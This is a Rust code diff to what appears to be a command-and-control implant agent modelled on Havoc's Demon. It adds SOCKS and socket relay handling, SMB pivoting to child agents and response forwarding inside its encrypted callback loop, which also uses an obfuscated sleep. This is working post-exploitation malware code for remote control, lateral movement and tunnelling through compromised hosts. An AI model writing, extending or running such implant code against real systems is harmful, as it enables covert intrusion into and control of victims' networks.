@@ -3,7 +3,6 @@ use red_cell_common::demon::{DemonCommand, DemonMessage, DemonPackage};
 use tracing::{info, warn};
 
 use super::SpecterAgent;
-use super::screen_bridge::ScreenTransport;
 #[cfg(windows)]
 use crate::bof_transport::SendOutcome;
 use crate::dispatch::{self, DispatchResult};
@@ -13,7 +12,7 @@ use crate::ecdh::{
 use crate::error::SpecterError;
 
 impl SpecterAgent {
-    /// Perform the ECDH registration handshake (replaces `init_handshake`).
+    /// Perform the ECDH registration handshake (the only supported handshake).
     pub(super) async fn ecdh_init_handshake(&mut self) -> Result<(), SpecterError> {
         let key_str = self
             .config
@@ -92,7 +91,7 @@ impl SpecterAgent {
         Ok(())
     }
 
-    /// Main ECDH run loop (used instead of `run` when listener_pub_key is set).
+    /// Main callback loop (Native Wire v3 + ECDH).
     pub(super) async fn run_ecdh_loop(&mut self) -> Result<(), SpecterError> {
         // 连续发送/解析失败计数：达到阈值即判定服务端已丢弃本会话（典型场景是
         // master 重启后 `ts_ecdh_sessions` 被重建），清空本地会话并重新注册。
@@ -112,7 +111,7 @@ impl SpecterAgent {
 
             let delay = self.compute_sleep_delay();
             // 推流期间按目标帧率推进（采集阻塞 + 补差），未推流时保持原混淆睡眠。
-            self.sleep_with_stream(delay, ScreenTransport::Ecdh).await;
+            self.sleep_with_stream(delay).await;
 
             let message = match self.ecdh_checkin_and_get_job().await {
                 Ok(m) => {
@@ -152,6 +151,54 @@ impl SpecterAgent {
                     continue;
                 }
 
+                // CommandSocket requires async I/O — handle it directly rather
+                // than going through the synchronous dispatch() path.
+                if package.command_id == u32::from(DemonCommand::CommandSocket) {
+                    if let Err(e) =
+                        self.socket_state.handle_command(package.request_id, &package.payload).await
+                    {
+                        warn!(
+                            agent_id = format_args!("0x{:08X}", self.agent_id),
+                            error = %e,
+                            "socket command failed"
+                        );
+                    }
+                    continue;
+                }
+
+                // CommandPivot manages SMB pipe state — handle it directly so
+                // the PivotState can track connections and poll them later.
+                if package.command_id == u32::from(DemonCommand::CommandPivot) {
+                    match self.handle_pivot_command(&package.payload).await {
+                        Ok(Some(resp)) => {
+                            let rid = if resp.request_id != 0 {
+                                resp.request_id
+                            } else {
+                                package.request_id
+                            };
+                            if let Err(e) = self
+                                .ecdh_send_raw_callback(resp.command_id, rid, &resp.payload)
+                                .await
+                            {
+                                warn!(
+                                    agent_id = format_args!("0x{:08X}", self.agent_id),
+                                    error = %e,
+                                    "failed to send pivot response"
+                                );
+                            }
+                        }
+                        Ok(None) => {}
+                        Err(e) => {
+                            warn!(
+                                agent_id = format_args!("0x{:08X}", self.agent_id),
+                                error = %e,
+                                "pivot command failed"
+                            );
+                        }
+                    }
+                    continue;
+                }
+
                 // 屏幕 UDP 通道上的 KCP 会话（独立推流线程优先，其次内联 UDP）。
                 #[cfg(windows)]
                 let transport = self.screen_kcp_session();
@@ -170,6 +217,54 @@ impl SpecterAgent {
                 );
                 if self.handle_ecdh_dispatch_result(package.request_id, result).await {
                     return Ok(());
+                }
+            }
+
+            // Poll active sockets, listeners, relays, and SOCKS clients.
+            if self.socket_state.has_active_connections()
+                && let Err(e) = self.socket_state.poll().await
+            {
+                warn!(
+                    agent_id = format_args!("0x{:08X}", self.agent_id),
+                    error = %e,
+                    "socket poll failed"
+                );
+            }
+            for resp in self.socket_state.drain_responses() {
+                let req_id = resp.request_id;
+                if let Err(e) =
+                    self.ecdh_send_raw_callback(resp.command_id, req_id, &resp.payload).await
+                {
+                    warn!(
+                        agent_id = format_args!("0x{:08X}", self.agent_id),
+                        command_id = resp.command_id,
+                        error = %e,
+                        "failed to send socket response"
+                    );
+                }
+            }
+
+            // Poll connected SMB pivots for child agent responses (mirrors Demon's PivotPush).
+            if self.pivot_state.has_active_pivots()
+                && let Err(e) = self.poll_pivots().await
+            {
+                warn!(
+                    agent_id = format_args!("0x{:08X}", self.agent_id),
+                    error = %e,
+                    "pivot poll failed"
+                );
+            }
+            for resp in self.pivot_state.drain_responses() {
+                let req_id = resp.request_id;
+                if let Err(e) =
+                    self.ecdh_send_raw_callback(resp.command_id, req_id, &resp.payload).await
+                {
+                    warn!(
+                        agent_id = format_args!("0x{:08X}", self.agent_id),
+                        command_id = resp.command_id,
+                        error = %e,
+                        "failed to send pivot response"
+                    );
                 }
             }
 
